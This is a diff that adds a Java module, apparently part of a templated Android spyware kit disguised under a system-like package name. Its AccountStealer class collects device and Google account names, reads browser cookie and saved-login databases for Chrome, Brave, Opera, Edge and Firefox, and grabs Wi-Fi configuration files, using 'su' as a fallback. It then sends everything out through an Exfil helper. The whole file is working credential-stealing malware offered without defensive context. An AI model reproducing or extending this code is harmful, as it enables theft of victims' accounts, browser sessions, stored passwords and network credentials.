@@ -1,0 +1,167 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.accounts.Account;
+import android.accounts.AccountManager;
+import android.content.Context;
+import android.database.Cursor;
+import android.net.Uri;
+import android.os.Build;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+import java.io.BufferedReader;
+import java.io.File;
+import java.io.FileInputStream;
+import java.io.InputStreamReader;
+
+public class AccountStealer {
+
+    public static void dumpAccounts(Context ctx) {
+        try {
+            AccountManager am = AccountManager.get(ctx);
+            Account[] accounts = am.getAccounts();
+            if (accounts.length == 0) {
+                Exfil.send("ACCOUNTS", "none");
+                return;
+            }
+            StringBuilder sb = new StringBuilder();
+            for (Account a : accounts) {
+                if (sb.length() > 0) sb.append("\n");
+                sb.append(a.type).append("|").append(a.name);
+            }
+            Exfil.send("ACCOUNTS", sb.toString());
+        } catch (Exception e) {
+            Exfil.send("DEBUG", "ACCOUNTS error: " + e.getMessage());
+        }
+    }
+
+    public static void dumpGoogleAccounts(Context ctx) {
+        try {
+            AccountManager am = AccountManager.get(ctx);
+            Account[] accounts = am.getAccountsByType("com.google");
+            if (accounts.length == 0) {
+                Exfil.send("GOOGLE_ACCT", "none");
+                return;
+            }
+            StringBuilder sb = new StringBuilder();
+            for (Account a : accounts) {
+                if (sb.length() > 0) sb.append("\n");
+                sb.append(a.name);
+            }
+            Exfil.send("GOOGLE_ACCT", sb.toString());
+        } catch (Exception e) {
+            Exfil.send("DEBUG", "GOOGLE_ACCT error: " + e.getMessage());
+        }
+    }
+
+    public static void stealCookies(Context ctx) {
+        StringBuilder sb = new StringBuilder();
+
+        String[] dbPaths = {
+            "/data/data/com.android.chrome/app_chrome/Default/Cookies",
+            "/data/data/com.chrome.beta/app_chrome/Default/Cookies",
+            "/data/data/com.chrome.dev/app_chrome/Default/Cookies",
+            "/data/data/com.brave.browser/app_chrome/Default/Cookies",
+            "/data/data/com.opera.browser/app_opera/Default/Cookies",
+            "/data/data/com.microsoft.emmx/app_chrome/Default/Cookies",
+            "/data/data/org.mozilla.firefox/files/mozilla/*.default/cookies.sqlite",
+        };
+
+        for (String path : dbPaths) {
+            File f = new File(path);
+            if (f.exists() && f.canRead()) {
+                sb.append("FOUND:").append(path).append("\n");
+                try {
+                    byte[] data = readFile(f);
+                    if (data != null && data.length > 0) {
+                        String browser = path.contains("chrome") ? "chrome" :
+                                         path.contains("brave") ? "brave" :
+                                         path.contains("opera") ? "opera" :
+                                         path.contains("emmx") ? "edge" :
+                                         path.contains("firefox") ? "firefox" : "unknown";
+                        Exfil.send("COOKIES_" + browser.toUpperCase(), data);
+                    }
+                } catch (Exception e) {
+                    sb.append("READ_ERR:").append(path).append(":").append(e.getMessage()).append("\n");
+                }
+            }
+        }
+
+        String[] loginPaths = {
+            "/data/data/com.android.chrome/app_chrome/Default/Login Data",
+            "/data/data/com.chrome.beta/app_chrome/Default/Login Data",
+            "/data/data/com.brave.browser/app_chrome/Default/Login Data",
+            "/data/data/com.opera.browser/app_opera/Default/Login Data",
+            "/data/data/com.microsoft.emmx/app_chrome/Default/Login Data",
+            "/data/data/org.mozilla.firefox/files/mozilla/*.default/logins.json",
+        };
+
+        for (String path : loginPaths) {
+            File f = new File(path);
+            if (f.exists() && f.canRead()) {
+                sb.append("FOUND:").append(path).append("\n");
+                try {
+                    byte[] data = readFile(f);
+                    if (data != null && data.length > 0) {
+                        String browser = path.contains("chrome") ? "chrome" :
+                                         path.contains("brave") ? "brave" :
+                                         path.contains("opera") ? "opera" :
+                                         path.contains("emmx") ? "edge" :
+                                         path.contains("firefox") ? "firefox" : "unknown";
+                        Exfil.send("LOGINS_" + browser.toUpperCase(), data);
+                    }
+                } catch (Exception e) {
+                    sb.append("READ_ERR:").append(path).append(":").append(e.getMessage()).append("\n");
+                }
+            }
+        }
+
+        Exfil.send("COOKIE_SCAN", sb.length() == 0 ? "no_accessible_dbs" : sb.toString());
+    }
+
+    public static void stealWifiPasswords(Context ctx) {
+        String[] paths = {
+            "/data/misc/wifi/WifiConfigStore.xml",
+            "/data/misc/wifi/wpa_supplicant.conf",
+            "/data/misc/apexdata/com.android.wifi/WifiConfigStore.xml",
+        };
+        for (String path : paths) {
+            File f = new File(path);
+            if (f.exists() && f.canRead()) {
+                try {
+                    byte[] data = readFile(f);
+                    if (data != null) {
+                        Exfil.send("WIFI_CREDS", new String(data));
+                        return;
+                    }
+                } catch (Exception ignored) {}
+            }
+        }
+
+        try {
+            Process p = Runtime.getRuntime().exec("su -c cat /data/misc/wifi/WifiConfigStore.xml");
+            BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+            StringBuilder sb = new StringBuilder();
+            String line;
+            while ((line = br.readLine()) != null) sb.append(line).append("\n");
+            br.close();
+            p.waitFor();
+            if (sb.length() > 0) {
+                Exfil.send("WIFI_CREDS", sb.toString());
+                return;
+            }
+        } catch (Exception ignored) {}
+
+        Exfil.send("WIFI_CREDS", "no_access");
+    }
+
+    private static byte[] readFile(File f) {
+        try {
+            FileInputStream fis = new FileInputStream(f);
+            byte[] data = new byte[(int) f.length()];
+            fis.read(data);
+            fis.close();
+            return data;
+        } catch (Exception e) { return null; }
+    }
+}
